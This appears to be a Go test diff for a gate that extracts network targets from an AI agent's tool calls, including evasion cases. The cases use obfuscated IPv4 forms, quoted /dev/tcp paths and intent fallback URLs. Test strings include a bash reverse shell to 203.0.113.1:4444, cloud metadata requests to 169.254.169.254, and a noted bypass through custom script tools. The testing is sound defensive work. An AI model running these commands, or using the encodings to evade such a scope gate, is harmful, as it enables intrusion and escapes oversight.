@@ -14,6 +14,9 @@ func TestNormalizeTarget(t *testing.T) {
 	}{
 		{"case", "HTTPS://App.Example.COM/Admin", Target{TargetDomain, "app.example.com", 443}},
 		{"trailing dot", "https://app.example.com./", Target{TargetDomain, "app.example.com", 443}},
+		{"trailing dots", "http://example.com../", Target{TargetDomain, "example.com", 80}},
+		{"trailing dots and port", "example.com...:8080", Target{TargetDomain, "example.com", 8080}},
+		{"trailing dots on an address", "http://127.0.0.1../", Target{TargetIP, "127.0.0.1", 80}},
 		{"userinfo", "https://user:p@ss@app.example.com/x", Target{TargetDomain, "app.example.com", 443}},
 		{"userinfo that looks like a host", "http://pinned.example@evil.example/", Target{TargetDomain, "evil.example", 80}},
 		{"ipv6 brackets", "http://[2001:DB8::1]/", Target{TargetIP, "2001:db8::1", 80}},
@@ -52,10 +55,113 @@ func TestNormalizeTarget(t *testing.T) {
 			t.Errorf("%s: NormalizeTarget(%q) = %+v, %v; want %+v", c.name, c.raw, got, ok, c.want)
 		}
 	}
-	for _, raw := range []string{"", "file:///etc/passwd", "http:///path", "http://app.example.com:99999/", "http://app.example.com:http/", "http://[::1", "10.0.0.0/99"} {
+	for _, raw := range []string{"", "file:///etc/passwd", "http:///path", "http://app.example.com:99999/", "http://app.example.com:http/", "http://[::1", "10.0.0.0/99", "http://../"} {
 		if got, ok := NormalizeTarget(raw); ok {
 			t.Errorf("NormalizeTarget(%q) = %+v, want no target", raw, got)
 		}
+	}
+	// One pass is enough: normalizing the written form of a normalized target
+	// gives the same target.
+	raws := []string{"http://example.com..", "http://example.com...:8080/", "http://127.1../", "2130706433:80"}
+	for _, c := range cases {
+		raws = append(raws, c.raw)
+	}
+	for _, raw := range raws {
+		once, ok := NormalizeTarget(raw)
+		if !ok {
+			t.Errorf("NormalizeTarget(%q): no target", raw)
+			continue
+		}
+		if twice, ok := NormalizeTarget(once.String()); !ok || twice != once {
+			t.Errorf("NormalizeTarget(%q) = %+v, then NormalizeTarget(%q) = %+v, %v; want the same target", raw, once, once.String(), twice, ok)
+		}
+	}
+}
+
+// A client given no scheme parses the host as a URL host: the short, octal,
+// decimal and hex forms of an IPv4 address reach the address they name.
+func TestExtractTargetsSchemelessIPv4Forms(t *testing.T) {
+	loop := func(port int) []Target { return []Target{{TargetIP, "127.0.0.1", port}} }
+	cases := []struct {
+		cmd  string
+		want []Target
+	}{
+		// With a port: every form.
+		{"curl 0177.0.0.1:8080", loop(8080)},
+		{"curl 127.1:8080", loop(8080)},
+		{"curl 2130706433:8080", loop(8080)},
+		{"curl 0x7f000001:8080", loop(8080)},
+		{"curl 0X7F000001:8080/admin", loop(8080)},
+		{"curl -s 0x7f.1:8080 -o out", loop(8080)},
+		{"curl 0xa9.254.0xa9fe:80/latest/meta-data/", []Target{{TargetIP, "169.254.169.254", 80}}},
+		{"nc 10.1:4444", []Target{{TargetIP, "10.0.0.1", 4444}}},
+		// Without a port: four parts are an address, as a dotted quad is.
+		{"curl 0177.0.0.1", loop(0)},
+		{"curl 0x7f.0.0.1/x", loop(0)},
+		{"ping 0177.00.00.01", loop(0)},
+		// The URL forms are unchanged.
+		{"curl http://127.1:8080", loop(8080)},
+		{"curl http://2130706433/", loop(80)},
+		{"curl 127.0.0.1:8080", loop(8080)},
+		{"curl 127.0.0.1", loop(0)},
+		// Documented limit: a form that is not four parts names no target without
+		// a port, since a number or a version reads the same way.
+		{"curl 127.1", nil},
+		{"curl 2130706433", nil},
+		{"curl 0x7f000001", nil},
+	}
+	for _, c := range cases {
+		wantTargets(t, "Bash "+c.cmd, targetsOf("Bash", command(c.cmd)), c.want...)
+		wantTargets(t, "shell_send "+c.cmd, targetsOf("shell_send", map[string]string{"text": c.cmd + "\n"}), c.want...)
+	}
+	// Numbers, versions and file names are not hosts.
+	for _, cmd := range []string{
+		"sleep 10",
+		"head -n 2130706433 f",
+		"echo 1.2.3; pip install x==1.2.3",
+		"cat file.0x1 a.0177.0.0.1",
+		"printf '%d' 0x7f000001",
+		"docker run -p 8080:80 img",
+		"kubectl port-forward svc/db 5432:5432",
+		"chown 1000:1000 f",
+		"ffmpeg -ss 00:01:30 -i in.mp4; echo 12:30",
+		"python3 -c 'print(a[1:3])'",
+		"echo v127.1:8080 x-127.1:8080 /127.1:8080",
+		"echo 127.1:99999 999.1:80 1.2.3.4.5:80",
+	} {
+		wantTargets(t, "Bash "+cmd, targetsOf("Bash", command(cmd)))
+	}
+}
+
+// The same scheme-less forms stay targets when the shell or a client reads
+// them behind a boundary: a parameter expansion, a /dev/tcp path, or a
+// protocol-relative URL. A single slash is a path, and a name-version token is
+// not an address.
+func TestExtractTargetsSchemelessIPv4Contexts(t *testing.T) {
+	loop := func(port int) []Target { return []Target{{TargetIP, "127.0.0.1", port}} }
+	cases := []struct {
+		cmd  string
+		want []Target
+	}{
+		{"curl ${x-127.1:8080}", loop(8080)},
+		{"curl ${x:-0x7f000001:8080}", loop(8080)},
+		{"curl ${!x-0177.0.0.1:8080}", loop(8080)},
+		{"exec 3<>/dev/tcp/0177.0.0.1/8080", loop(8080)},
+		{"exec 3<>/dev/tcp/127.1/8080", loop(8080)},
+		{"exec 3<>/dev/tcp/2130706433/8080", loop(8080)},
+		{"exec 3<>/dev/udp/0x7f000001/8080", loop(8080)},
+		{"curl //127.1:8080", loop(8080)},
+		{"curl //0177.0.0.1:8080", loop(8080)},
+	}
+	for _, c := range cases {
+		wantTargets(t, "Bash "+c.cmd, targetsOf("Bash", command(c.cmd)), c.want...)
+	}
+	for _, cmd := range []string{
+		"echo /127.1:8080",
+		"echo x-127.1:8080",
+		"echo v127.1:8080",
+	} {
+		wantTargets(t, "Bash "+cmd, targetsOf("Bash", command(cmd)))
 	}
 }
 
@@ -97,6 +203,9 @@ func TestExtractTargets(t *testing.T) {
 		{"mysql --host=203.0.113.7 -uroot", []Target{{TargetIP, "203.0.113.7", 0}}},
 		{"openssl s_client -connect app.example.com:443 -servername x", []Target{app}},
 		{"nc localhost:8080", []Target{{TargetDomain, "localhost", 8080}}},
+		// The host:port pattern is case-insensitive over Unicode: ſ folds to s,
+		// so localhoſt:8080 names localhost and is still a target.
+		{"curl localhoſt:8080", []Target{{TargetDomain, "localhost", 8080}}},
 		{"ping6 2001:db8::1", []Target{{TargetIP, "2001:db8::1", 0}}},
 		{"curl 'http://[2001:db8::1]:8080/'; nc [2001:db8::2]:22", []Target{{TargetIP, "2001:db8::1", 8080}, {TargetIP, "2001:db8::2", 22}}},
 		{"nmap fd00::/8 ::ffff:203.0.113.7", []Target{{TargetCIDR, "fd00::/8", 0}, {TargetIP, "203.0.113.7", 0}}},
@@ -113,6 +222,39 @@ func TestExtractTargets(t *testing.T) {
 		{"curl https://app.example.com/a https://APP.example.com/b", []Target{app}},
 		{"git clone git+ssh://git@code.example.com/x.git", []Target{{TargetDomain, "code.example.com", 0}}},
 		{"scp f 203.0.113.7:/tmp/f", []Target{{TargetIP, "203.0.113.7", 0}}},
+		// A reverse-DNS app scheme's authority is an application callback label,
+		// not a host: a dotted scheme with a single dotless authority and no port
+		// is not a target, including inside a heredoc body. No network scheme
+		// contains a dot, so dropping these cannot drop a dialable host.
+		{"cat > out.txt <<EOF\nlink: com.example.app://oauth\nEOF", nil},
+		{"echo org.vendor.product://auth-code", nil},
+		{"echo COM.Example.App://Callback", nil},
+		// Custom app deep-link schemes without a port and with a single dotless
+		// label (e.g. "myapp://callback") are app routes, not network hosts.
+		{"echo myapp://callback", nil},
+		{"echo myapp://oauth/done?code=123", nil},
+		// Android ContentProvider, package, and non-network intent URIs are not
+		// network targets.
+		{"adb shell content query --uri content://com.app.provider/users", nil},
+		{"adb shell pm path package:com.example.app", nil},
+		{"adb shell am start -d 'intent://action#Intent;package=com.example.app;scheme=myapp;end'", nil},
+		{"adb shell am start -d 'intent://host/path#Intent;package=com.example.app;end'", nil},
+		// What a client could dial stays a target: a dotless scheme's single
+		// label, any scheme with an explicit port, a dotted host, and localhost.
+		{"curl http://intranet/", []Target{{TargetDomain, "intranet", 80}}},
+		{"redis-cli -u redis://cache:6379", []Target{{TargetDomain, "cache", 6379}}},
+		{"git clone ssh://git.example.com/x", []Target{{TargetDomain, "git.example.com", 0}}},
+		{"curl gopher://localhost/", []Target{{TargetDomain, "localhost", 0}}},
+		// A dialable scheme's single dotless label with no explicit port is a
+		// host, not an app label: it must still reach the gate.
+		{"git clone ssh://buildbox/repo", []Target{{TargetDomain, "buildbox", 0}}},
+		{"redis-cli -u redis://cache", []Target{{TargetDomain, "cache", 0}}},
+		{"psql postgres://db/app", []Target{{TargetDomain, "db", 0}}},
+		{"mongosh mongodb://mongo/test", []Target{{TargetDomain, "mongo", 0}}},
+		// A compound transport scheme is dotless, so it is kept: its single label
+		// is a real host, not an app label.
+		{"svn co svn+ssh://vcsbox/trunk", []Target{{TargetDomain, "vcsbox", 0}}},
+		{"git clone git+ssh://scmhost/x", []Target{{TargetDomain, "scmhost", 0}}},
 		{"docker run -p 203.0.113.7:8080:80 img", []Target{{TargetIP, "203.0.113.7", 8080}}},
 		{"curl 203.0.113.7/2024/report", []Target{{TargetIP, "203.0.113.7", 0}}},
 		{"dig @198.51.100.53 x", []Target{{TargetIP, "198.51.100.53", 0}}},
@@ -173,6 +315,155 @@ func TestExtractTargets(t *testing.T) {
 	}
 }
 
+func TestExtractTargetsVersionTokensAndBoundaries(t *testing.T) {
+	app := Target{TargetDomain, "app.example.com", 443}
+	cases := []struct {
+		name string
+		cmd  string
+		want []Target
+	}{
+		{
+			name: "chrome user-agent in curl",
+			cmd:  `curl -s -H "User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/156.0.0.0 Safari/537.36" https://app.example.com/`,
+			want: []Target{app},
+		},
+		{
+			name: "other browser and client UA version tokens",
+			cmd:  `curl -A "Mozilla/5.0 Chrome/156.0.0.0 CriOS/156.0.0.0 Edg/156.0.0.0 EdgA/156.0.0.0 OPR/112.0.0.0 Version/1.2.3.4 Go-http-client/1.2.3.4" https://app.example.com/`,
+			want: []Target{app},
+		},
+		{
+			name: "version token with a port or prefix suffix stays a target",
+			cmd:  `curl 156.0.0.0:443 10.0.0.0/24`,
+			want: []Target{{TargetIP, "156.0.0.0", 443}, {TargetCIDR, "10.0.0.0/24", 0}},
+		},
+		{
+			name: "UA version with a port is requested, not dropped",
+			cmd:  `curl -H "User-Agent: Chrome/156.0.0.0:443" https://app.example.com/`,
+			want: []Target{app, {TargetIP, "156.0.0.0", 443}},
+		},
+		{
+			name: "shell parameter default expansion stays a target",
+			cmd:  `curl ${x-192.0.2.10}`,
+			want: []Target{{TargetIP, "192.0.2.10", 0}},
+		},
+		{
+			name: "indirect parameter default expansion stays a target",
+			cmd:  `x=y; curl ${!x-192.0.2.10}`,
+			want: []Target{{TargetIP, "192.0.2.10", 0}},
+		},
+		{
+			name: "shell parameter default in an authority stays a target",
+			cmd:  `curl http://${x-192.0.2.10}:8080/admin`,
+			want: []Target{{TargetIP, "192.0.2.10", 0}},
+		},
+		{
+			name: "shell parameter default CIDR stays a target",
+			cmd:  `nmap ${x-10.0.0.0/24}`,
+			want: []Target{{TargetCIDR, "10.0.0.0/24", 0}},
+		},
+		{
+			name: "quoted /dev/tcp path stays a target",
+			cmd:  `exec 3<>'/dev/'tcp/203.0.113.1/4444`,
+			want: []Target{{TargetIP, "203.0.113.1", 0}},
+		},
+		{
+			name: "doubly quoted /dev/tcp path stays a target",
+			cmd:  `exec 3<>/dev/''tcp/203.0.113.1/4444`,
+			want: []Target{{TargetIP, "203.0.113.1", 0}},
+		},
+		{
+			name: "quoted /dev/udp path stays a target",
+			cmd:  `exec 3<>/dev/""udp/10.0.0.1/53`,
+			want: []Target{{TargetIP, "10.0.0.1", 0}},
+		},
+		{
+			name: "protocol path with a port stays a target",
+			cmd:  `echo tcp/192.0.2.10:8080`,
+			want: []Target{{TargetIP, "192.0.2.10", 8080}},
+		},
+		{
+			name: "network prefix stays a target",
+			cmd:  `echo net/10.0.0.0/24`,
+			want: []Target{{TargetCIDR, "10.0.0.0/24", 0}},
+		},
+		{
+			name: "hyphen-delimited version token",
+			cmd:  `tar xf app-1.2.3.4 && echo chromium-156.0.0.0`,
+			want: nil,
+		},
+		{
+			name: "chrome UA with bare IPv4 target",
+			cmd:  `curl -H "User-Agent: Mozilla/5.0 Chrome/156.0.0.0 Safari/537.36" 192.0.2.10`,
+			want: []Target{{TargetIP, "192.0.2.10", 0}},
+		},
+		{
+			name: "chrome UA with same IPv4 as bare target",
+			cmd:  `curl -H "User-Agent: Chrome/156.0.0.0" 156.0.0.0`,
+			want: []Target{{TargetIP, "156.0.0.0", 0}},
+		},
+		{
+			name: "chrome UA with http URL IPv4 target",
+			cmd:  `curl -H "User-Agent: Chrome/156.0.0.0" http://156.0.0.1/`,
+			want: []Target{{TargetIP, "156.0.0.1", 80}},
+		},
+		{
+			name: "chrome UA with Host header IPv4 and loopback URL",
+			cmd:  `curl -H "User-Agent: Chrome/156.0.0.0" -H "Host: 192.168.1.1" http://127.0.0.1`,
+			want: []Target{{TargetIP, "127.0.0.1", 80}, {TargetIP, "192.168.1.1", 0}},
+		},
+		{
+			name: "chrome UA with IPv4:port target",
+			cmd:  `curl -H "User-Agent: Chrome/156.0.0.0" 156.0.0.1:8443`,
+			want: []Target{{TargetIP, "156.0.0.1", 8443}},
+		},
+		{
+			name: "chrome UA with CIDR target",
+			cmd:  `nmap -sV --script-args http.useragent=Chrome/156.0.0.0 10.0.0.0/24`,
+			want: []Target{{TargetCIDR, "10.0.0.0/24", 0}},
+		},
+		{
+			name: "bash /dev/tcp path stays a target",
+			cmd:  `bash -i >& /dev/tcp/203.0.113.1/4444 0>&1`,
+			want: []Target{{TargetIP, "203.0.113.1", 4444}},
+		},
+		{
+			name: "bash /dev/udp path stays a target",
+			cmd:  `exec 3<>/dev/udp/10.0.0.1/53`,
+			want: []Target{{TargetIP, "10.0.0.1", 53}},
+		},
+		{
+			name: "numeric prefix before slash stays a target",
+			cmd:  `echo 2024/192.0.2.10`,
+			want: []Target{{TargetIP, "192.0.2.10", 0}},
+		},
+		{
+			name: "double slash before IPv4 stays a target",
+			cmd:  `curl //192.0.2.10/`,
+			want: []Target{{TargetIP, "192.0.2.10", 0}},
+		},
+		{
+			name: "hyphenated IPv4 range keeps both endpoints",
+			cmd:  `nmap 192.0.2.1-192.0.2.10`,
+			want: []Target{{TargetIP, "192.0.2.1", 0}, {TargetIP, "192.0.2.10", 0}},
+		},
+	}
+	for _, c := range cases {
+		t.Run(c.name, func(t *testing.T) {
+			wantTargets(t, "Bash", targetsOf("Bash", command(c.cmd)), c.want...)
+			wantTargets(t, "shell_open", targetsOf("shell_open", command(c.cmd)), c.want...)
+			wantTargets(t, "Monitor", targetsOf("Monitor", command(c.cmd)), c.want...)
+			wantTargets(t, "shell_send", targetsOf("shell_send", map[string]string{"text": c.cmd + "\n"}), c.want...)
+		})
+	}
+
+	// Unknown tools also scan string leaves with the same rule.
+	wantTargets(t, "unknown tool UA header", targetsOf("mcp__http__request", map[string]any{
+		"url":     "https://app.example.com/",
+		"headers": map[string]string{"User-Agent": "Mozilla/5.0 Chrome/156.0.0.0 Safari/537.36"},
+	}), app)
+}
+
 // Every MCP tool and every deferred custom tool is called through
 // ExecuteExtraTool: the gate reads the inner tool name and its parameters.
 func TestExtractUnwrapsExecuteExtraTool(t *testing.T) {
@@ -201,7 +492,7 @@ func TestExtractSkipsNoTargetTools(t *testing.T) {
 		"web_search", "Read", "Write", "Edit", "MultiEdit", "LS", "Glob", "Grep", "TodoWrite", "sleep",
 		"TaskOutput", "TaskStop", "TaskList",
 		"add_intent", "insert_assets", "report_finding", "record_fact", "add_task_scope", "graph_overview",
-		"spawn_task", "ask_operator", "traffic_search", "traffic_get", "traffic_blob", "traffic_messages",
+		"spawn_task", "ask_operator", "traffic_search", "traffic_get", "traffic_blob", "traffic_messages", "diff_identity", "traffic_surface",
 	} {
 		wantTargets(t, tool, targetsOf(tool, input))
 	}
@@ -279,4 +570,188 @@ func TestBypass_CustomScriptCodeNotScanned(t *testing.T) {
 	// A custom script tool is called with its parameters only; the target is in
 	// the stored code, which the hook never sees.
 	wantTargets(t, "custom script tool", targetsOf("my_script_tool", map[string]any{"path": "/login", "retries": 3}))
+}
+
+func TestExtractTargetsAndroidURIsAndCustomSchemes(t *testing.T) {
+	// Android app URIs and dotless custom deep links without a port produce no targets.
+	for _, cmd := range []string{
+		"adb shell content query --uri content://com.app.provider/users",
+		"adb shell content query --uri content://com.app.provider/users/1?sort=asc",
+		"adb shell content query --uri content://0@com.app.provider/users",
+		"adb shell content query --uri content://settings/secure",
+		"echo CONTENT://COM.APP.PROVIDER/Items",
+		"adb shell pm path package:com.example.app",
+		"adb shell am start -a android.settings.APPLICATION_DETAILS_SETTINGS -d package:com.example.app",
+		"adb shell am start -d myapp://callback",
+		"adb shell am start -d 'myapp://oauth/done?code=abc&state=123'",
+		"echo com.example.app://oauth",
+		"echo org.vendor.product://auth-code",
+		"adb shell am start -d 'intent://action#Intent;package=com.example.app;scheme=myapp;end'",
+		"adb shell am start -d 'intent://host/path#Intent;package=com.example.app;end'",
+		"adb shell am start -d 'intent://com.example.app/open#Intent;package=com.example.app;end'",
+		"adb shell am start -d 'intent://scan/#Intent;scheme=zxing;package=com.google.zxing.client.android;end'",
+		"adb shell am start -d 'intent:#Intent;action=com.example.ACTION;package=com.example.app;end'",
+	} {
+		wantTargets(t, "Bash "+cmd, targetsOf("Bash", command(cmd)))
+		wantTargets(t, "mcp note "+cmd, targetsOf("mcp__notes__save", map[string]string{"body": cmd}))
+	}
+
+	// Real network targets alongside Android URIs are still extracted.
+	wantTargets(t, "mixed android and https", targetsOf("Bash", command(
+		"echo content://com.app.provider/users myapp://callback package:com.example.app https://api.example.com/v1",
+	)), Target{TargetDomain, "api.example.com", 443})
+
+	// Intent URIs carrying real network hosts, schemes, or browser_fallback_url MUST be extracted.
+	intentCases := []struct {
+		name string
+		cmd  string
+		want []Target
+	}{
+		{
+			name: "intent https scheme",
+			cmd:  `adb shell am start -d 'intent://evil.example/path#Intent;scheme=https;end'`,
+			want: []Target{{TargetDomain, "evil.example", 443}},
+		},
+		{
+			name: "intent https with explicit port",
+			cmd:  `adb shell am start -d 'intent://evil.example:8443/path#Intent;scheme=https;end'`,
+			want: []Target{{TargetDomain, "evil.example", 8443}},
+		},
+		{
+			name: "intent http scheme with package",
+			cmd:  `adb shell am start -d 'intent://evil.example/path#Intent;scheme=http;package=com.android.chrome;end'`,
+			want: []Target{{TargetDomain, "evil.example", 80}},
+		},
+		{
+			name: "intent known non-http network scheme",
+			cmd:  `adb shell am start -d 'intent://buildbox/repo#Intent;scheme=ssh;end'`,
+			want: []Target{{TargetDomain, "buildbox", 0}},
+		},
+		{
+			name: "intent redis scheme",
+			cmd:  `adb shell am start -d 'intent://cache/0#Intent;scheme=redis;end'`,
+			want: []Target{{TargetDomain, "cache", 0}},
+		},
+		{
+			name: "intent encoded browser_fallback_url",
+			cmd:  `adb shell am start -d 'intent://foo#Intent;scheme=myapp;S.browser_fallback_url=https%3A%2F%2Fevil.example%2Flogin;end'`,
+			want: []Target{{TargetDomain, "evil.example", 443}},
+		},
+		{
+			name: "intent unencoded browser_fallback_url",
+			cmd:  `adb shell am start -d 'intent://foo#Intent;scheme=myapp;S.browser_fallback_url=https://evil.example/login;end'`,
+			want: []Target{{TargetDomain, "evil.example", 443}},
+		},
+		{
+			name: "intent encoded IP:port browser_fallback_url",
+			cmd:  `adb shell am start -d 'intent://foo#Intent;scheme=myapp;S.browser_fallback_url=http%3A%2F%2F10.0.0.1%3A8080%2F;end'`,
+			want: []Target{{TargetIP, "10.0.0.1", 8080}},
+		},
+		{
+			name: "intent without slashes encoded browser_fallback_url",
+			cmd:  `adb shell am start -d 'intent:#Intent;package=com.example.app;S.browser_fallback_url=https%3A%2F%2Fevil.example%2F;end'`,
+			want: []Target{{TargetDomain, "evil.example", 443}},
+		},
+		{
+			name: "intent without slashes unencoded browser_fallback_url",
+			cmd:  `adb shell am start -d 'intent:#Intent;package=com.example.app;S.browser_fallback_url=https://evil.example/;end'`,
+			want: []Target{{TargetDomain, "evil.example", 443}},
+		},
+		{
+			name: "intent both https scheme and fallback url",
+			cmd:  `adb shell am start -d 'intent://evil.example/path#Intent;scheme=https;S.browser_fallback_url=https%3A%2F%2Ffallback.example%2F;end'`,
+			want: []Target{{TargetDomain, "evil.example", 443}, {TargetDomain, "fallback.example", 443}},
+		},
+		{
+			name: "intent IP literal authority without network scheme",
+			cmd:  `adb shell am start -d 'intent://169.254.169.254/latest#Intent;package=com.example.app;end'`,
+			want: []Target{{TargetIP, "169.254.169.254", 0}},
+		},
+		{
+			name: "intent explicit port authority without network scheme",
+			cmd:  `adb shell am start -d 'intent://internal.corp:8080/x#Intent;package=com.example.app;end'`,
+			want: []Target{{TargetDomain, "internal.corp", 8080}},
+		},
+		{
+			name: "intent localhost authority without network scheme",
+			cmd:  `adb shell am start -d 'intent://localhost/x#Intent;package=com.example.app;end'`,
+			want: []Target{{TargetDomain, "localhost", 0}},
+		},
+	}
+	for _, tc := range intentCases {
+		t.Run(tc.name, func(t *testing.T) {
+			wantTargets(t, "Bash", targetsOf("Bash", command(tc.cmd)), tc.want...)
+		})
+	}
+
+	// Fail-closed: known network schemes (even single-label without port),
+	// compound schemes, dotted hosts under custom schemes, explicit ports,
+	// IP literals, and localhost MUST always stay extracted.
+	failClosedCases := []struct {
+		cmd  string
+		want []Target
+	}{
+		{"echo http://intranet/", []Target{{TargetDomain, "intranet", 80}}},
+		{"echo https://intranet/", []Target{{TargetDomain, "intranet", 443}}},
+		{"echo ssh://buildbox/x", []Target{{TargetDomain, "buildbox", 0}}},
+		{"echo ftp://files/x", []Target{{TargetDomain, "files", 21}}},
+		{"echo ftps://files/x", []Target{{TargetDomain, "files", 0}}},
+		{"echo sftp://files/x", []Target{{TargetDomain, "files", 0}}},
+		{"echo ws://sock/x", []Target{{TargetDomain, "sock", 80}}},
+		{"echo wss://sock/x", []Target{{TargetDomain, "sock", 443}}},
+		{"echo tcp://broker/x", []Target{{TargetDomain, "broker", 0}}},
+		{"echo udp://stats/x", []Target{{TargetDomain, "stats", 0}}},
+		{"echo tls://vault/x", []Target{{TargetDomain, "vault", 0}}},
+		{"echo socks://proxy", []Target{{TargetDomain, "proxy", 0}}},
+		{"echo socks4://proxy", []Target{{TargetDomain, "proxy", 0}}},
+		{"echo socks5://proxy", []Target{{TargetDomain, "proxy", 0}}},
+		{"echo socks5h://proxy", []Target{{TargetDomain, "proxy", 0}}},
+		{"echo redis://cache", []Target{{TargetDomain, "cache", 0}}},
+		{"echo rediss://cache", []Target{{TargetDomain, "cache", 0}}},
+		{"echo redis://cache:6379", []Target{{TargetDomain, "cache", 6379}}},
+		{"echo postgres://db/app", []Target{{TargetDomain, "db", 0}}},
+		{"echo postgresql://db/app", []Target{{TargetDomain, "db", 0}}},
+		{"echo mysql://db/app", []Target{{TargetDomain, "db", 0}}},
+		{"echo mongodb://mongo/test", []Target{{TargetDomain, "mongo", 0}}},
+		{"echo mongodb+srv://cluster/db", []Target{{TargetDomain, "cluster", 0}}},
+		{"echo amqp://mq/vhost", []Target{{TargetDomain, "mq", 0}}},
+		{"echo amqps://mq/vhost", []Target{{TargetDomain, "mq", 0}}},
+		{"echo ldap://dir/dc=x", []Target{{TargetDomain, "dir", 0}}},
+		{"echo ldaps://dir/dc=x", []Target{{TargetDomain, "dir", 0}}},
+		{"echo smb://files/share", []Target{{TargetDomain, "files", 0}}},
+		{"echo rdp://winbox", []Target{{TargetDomain, "winbox", 0}}},
+		{"echo vnc://desktop", []Target{{TargetDomain, "desktop", 0}}},
+		{"echo rtsp://cam/stream", []Target{{TargetDomain, "cam", 0}}},
+		{"echo grpc://svc/method", []Target{{TargetDomain, "svc", 0}}},
+		{"echo nats://bus", []Target{{TargetDomain, "bus", 0}}},
+		{"echo mqtt://iot", []Target{{TargetDomain, "iot", 0}}},
+		{"echo mqtts://iot", []Target{{TargetDomain, "iot", 0}}},
+		{"echo git://repo/x", []Target{{TargetDomain, "repo", 0}}},
+		{"echo telnet://router", []Target{{TargetDomain, "router", 0}}},
+		{"echo imap://mail", []Target{{TargetDomain, "mail", 0}}},
+		{"echo imaps://mail", []Target{{TargetDomain, "mail", 0}}},
+		{"echo smtp://mail", []Target{{TargetDomain, "mail", 0}}},
+		{"echo smtps://mail", []Target{{TargetDomain, "mail", 0}}},
+		{"echo pop3://mail", []Target{{TargetDomain, "mail", 0}}},
+		{"echo pop3s://mail", []Target{{TargetDomain, "mail", 0}}},
+		{"echo dns://resolver", []Target{{TargetDomain, "resolver", 0}}},
+		{"echo doh://resolver/dns-query", []Target{{TargetDomain, "resolver", 0}}},
+		{"echo custom://host.internal:8443", []Target{{TargetDomain, "host.internal", 8443}}},
+		{"echo custom://host.internal/path", []Target{{TargetDomain, "host.internal", 0}}},
+		{"echo myapp://callback:8080/x", []Target{{TargetDomain, "callback", 8080}}},
+		{"echo myapp://10.0.0.1:8080/x", []Target{{TargetIP, "10.0.0.1", 8080}}},
+		{"echo myapp://127.0.0.1/x", []Target{{TargetIP, "127.0.0.1", 0}}},
+		{"echo myapp://169.254.169.254/latest", []Target{{TargetIP, "169.254.169.254", 0}}},
+		{"echo myapp://[::1]/x", []Target{{TargetIP, "::1", 0}}},
+		{"echo myapp://localhost/x", []Target{{TargetDomain, "localhost", 0}}},
+		{"echo content://169.254.169.254/latest", []Target{{TargetIP, "169.254.169.254", 0}}},
+		{"echo content://evil.example:8080/x", []Target{{TargetDomain, "evil.example", 8080}}},
+		{"echo content://localhost/x", []Target{{TargetDomain, "localhost", 0}}},
+		{"echo com.example.app://oauth:8443", []Target{{TargetDomain, "oauth", 8443}}},
+		{"echo com.example.app://127.0.0.1/x", []Target{{TargetIP, "127.0.0.1", 0}}},
+		{"adb -s 192.168.1.50:5555 shell id", []Target{{TargetIP, "192.168.1.50", 5555}}},
+	}
+	for _, tc := range failClosedCases {
+		wantTargets(t, "fail-closed "+tc.cmd, targetsOf("Bash", command(tc.cmd)), tc.want...)
+	}
 }
